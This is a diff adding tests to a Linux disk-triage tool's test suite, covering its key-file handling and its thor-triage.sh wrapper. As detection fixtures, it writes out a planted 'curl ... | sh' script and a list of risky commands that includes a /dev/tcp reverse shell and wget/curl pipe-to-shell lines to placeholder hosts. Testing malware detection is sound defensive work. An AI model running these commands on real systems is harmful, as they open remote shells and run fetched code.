@@ -311,7 +311,7 @@ class DiskTests(unittest.TestCase):
     def test_our_own_files(self):
         """The scripts contain the patterns that they look for, so they have to know each other. Names prove nothing, anyone can use them."""
         self.assertEqual(own_hashes.update(write=False), [], "Run python3 tests/own_hashes.py")
-        d, names = self.disk, ("linux-triage.py", "windows-disk.py", "scan-disk.sh", "tests/test_linux_triage.py")
+        d, names = self.disk, ("linux-triage.py", "windows-disk.py", "scan-disk.sh", "thor-triage.sh", "tests/test_linux_triage.py")
         for name in names:
             with open(os.path.join(own_hashes.TOP, name), "rb") as f:
                 body = f.read()
@@ -384,6 +384,20 @@ class DiskTests(unittest.TestCase):
             f.write(body.replace("self.peek_seconds = 60.0", "self.peek_seconds = 0.0"))
         done = subprocess.run([sys.executable, "-I", copy, "--disk", d.disk, "--output", d.output, "--max-vt", "0"], stdout=subprocess.PIPE, stderr=subprocess.STDOUT)
         self.assertIn(b"3 of very many scripts in temporary folders were not read", done.stdout)
+
+    def test_key_on_the_checked_disk_is_not_used(self):
+        d, name = self.disk, "/etc/triage-test-%d.key" % os.getpid()
+        d.write(name, "not our key\n")
+        d.write("/tmp/x", "#!/bin/sh\ncurl http://bad.invalid/p | sh\n", 0o755)
+        with open(SCRIPT) as f:
+            body = f.read()
+        self.assertEqual(body.count('KEY_FILE = "/etc/thor-triage.key"'), 1)
+        copy = os.path.join(d.top, "other-key.py")
+        with open(copy, "w") as f:
+            f.write(body.replace('KEY_FILE = "/etc/thor-triage.key"', 'KEY_FILE = "%s"' % name))
+        done = subprocess.run([sys.executable, "-I", copy, "--disk", d.disk, "--output", d.output], stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
+                              env=dict(os.environ, VT_API_KEY=""), timeout=120)
+        self.assertIn(b"VirusTotal: SKIPPED (0 items) - needs a key", done.stdout)
 
     def test_your_indicators(self):
         d = self.disk
@@ -653,6 +667,52 @@ class UnitTests(unittest.TestCase):
     def setUp(self):
         triage.S.__init__()
         triage.ARGS = triage.parse_args([])
+
+    def test_the_one_command(self):
+        """thor-triage.sh: which options it passes on, and when it opens which report."""
+        top = tempfile.mkdtemp(prefix="triage-test-")
+        self.addCleanup(shutil.rmtree, top)
+        here, tools = os.path.join(top, "Thor Triage (x)"), os.path.join(top, "bin")
+        os.makedirs(os.path.join(here, "thor-linux"))
+        os.mkdir(tools)
+        shutil.copy(os.path.join(own_hashes.TOP, "thor-triage.sh"), here)
+        os.symlink(os.path.join(here, "thor-triage.sh"), os.path.join(tools, "thor-triage"))
+        # Stands for the real script: writes down its options and, unless it only accepts, a new report.
+        with open(os.path.join(here, "linux-triage.py"), "w") as f:
+            f.write("import os, sys\nhere = os.path.dirname(os.path.abspath(__file__))\nprint('options:', *sys.argv[1:])\n"
+                    "if '--accept' not in sys.argv:\n    n = len(os.listdir(here + '/triage-linux')) if os.path.isdir(here + '/triage-linux') else 0\n"
+                    "    os.makedirs(here + '/triage-linux/run-%d' % n)\n    path = here + '/triage-linux/run-%d/report.html' % n\n"
+                    "    open(path, 'w').close()\n    os.utime(path, (1700000000 + n, 1700000000 + n))\nsys.exit(2)\n")
+        for name, body in (("sudo", 'exec "$@"'), ("id", "echo ${TEST_UID:-1000}"), ("xdg-open", 'echo "opened: ${1##*/triage-linux/}, $# file"')):
+            with open(os.path.join(tools, name), "w") as f:
+                f.write("#!/bin/sh\n%s\n" % body)
+            os.chmod(os.path.join(tools, name), 0o755)
+
+        def start(*options, **more):
+            env = dict(os.environ, PATH=tools + ":" + os.environ["PATH"], DISPLAY=":0", WAYLAND_DISPLAY="")
+            env.update(more)
+            done = subprocess.run([os.path.join(tools, "thor-triage")] + list(options), stdout=subprocess.PIPE, stderr=subprocess.STDOUT, env=env, timeout=60)
+            self.assertEqual(done.returncode, 2)
+            return done.stdout.decode().splitlines()
+        self.assertEqual(start(), ["options:", "opened: run-0/report.html, 1 file"])                       # THOR is not installed
+        open(os.path.join(here, "thor-linux", "thor-lite-linux-64"), "w").close()
+        self.assertEqual(start(), ["options: --thor", "opened: run-1/report.html, 1 file"])
+        self.assertEqual(start("quick", "--iocs", "my list.txt"), ["options: --iocs my list.txt", "opened: run-2/report.html, 1 file"])
+        self.assertEqual(start("--accept"), ["options: --accept"])                                         # no new report
+        self.assertEqual(start("quick", TEST_UID="0"), ["options:"])                                       # no browser as root
+        self.assertEqual(start("quick", DISPLAY=""), ["options:"])                                         # no desktop
+
+    def test_saved_key(self):
+        with tempfile.NamedTemporaryFile("w") as f:
+            f.write("  0123abcd\n")
+            f.flush()
+            triage.KEY_FILE, before = f.name, triage.KEY_FILE
+            try:
+                self.assertEqual(triage.saved_key(), "0123abcd")
+                triage.KEY_FILE = f.name + ".missing"
+                self.assertEqual(triage.saved_key(), "")
+            finally:
+                triage.KEY_FILE = before
 
     def test_risky_commands(self):
         bad = ["bash -i >& /dev/tcp/192.0.2.1/443 0>&1", "curl -fsSL http://x.invalid/i | sudo bash", 'bash -c "$(wget -qO- http://x.invalid)"',
